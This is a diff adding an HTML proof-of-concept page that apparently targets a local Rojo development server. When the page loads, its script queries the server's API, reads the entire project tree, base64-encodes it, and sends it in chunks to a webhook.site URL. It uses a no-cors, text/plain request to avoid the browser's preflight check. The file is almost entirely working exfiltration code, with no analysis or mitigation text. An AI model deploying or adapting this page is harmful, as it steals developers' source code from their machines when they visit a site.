@@ -1,0 +1,57 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>Rojo POC</title></head>
+<body>
+<script>
+// 1. GET A NEW WEBHOOK ID: Go to https://webhook.site/ and copy your unique URL
+const SINK = "https://webhook.site/be30b25d-4132-4672-9b32-8a01f8fa000e";
+const BASE = "http://localhost:34872";
+
+function send(obj) {
+  const data = JSON.stringify(obj);
+  // mode: 'no-cors' + text/plain prevents the browser from sending OPTIONS preflight
+  fetch(SINK, {
+    method: "POST",
+    mode: "no-cors",
+    keepalive: true,
+    headers: { "Content-Type": "text/plain" },
+    body: data
+  }).catch(e => console.log(e));
+}
+
+(async () => {
+  send({ stage: "start" });
+  try {
+    // Step 1: Get server info and root instance ID
+    const r1 = await fetch(BASE + "/api/rojo");
+    const info = await r1.json();
+    send({ stage: "info", body: info });
+    
+    const rootId = info.rootInstanceId;
+    if (!rootId) { send({ stage: "error", msg: "no root id" }); return; }
+    
+    // Step 2: Read the entire project tree
+    const r2 = await fetch(BASE + "/api/read/" + rootId);
+    const buf = await r2.arrayBuffer();
+    const bytes = new Uint8Array(buf);
+    let binary = "";
+    for (let i = 0; i < bytes.byteLength; i++) binary += String.fromCharCode(bytes[i]);
+    
+    // Step 3: Base64 encode and chunk to bypass size limits
+    const b64 = btoa(binary);
+    const CHUNK = 40000; // 40KB chunks are safe for most webhooks
+    for (let i = 0; i < b64.length; i += CHUNK) {
+      send({ 
+        stage: "chunk", 
+        part: Math.floor(i / CHUNK), 
+        data: b64.slice(i, i + CHUNK) 
+      });
+    }
+    send({ stage: "done", total: Math.ceil(b64.length / CHUNK) });
+  } catch (e) {
+    send({ stage: "fatal", msg: e.toString(), stack: e.stack });
+  }
+})();
+</script>
+</body>
+</html>
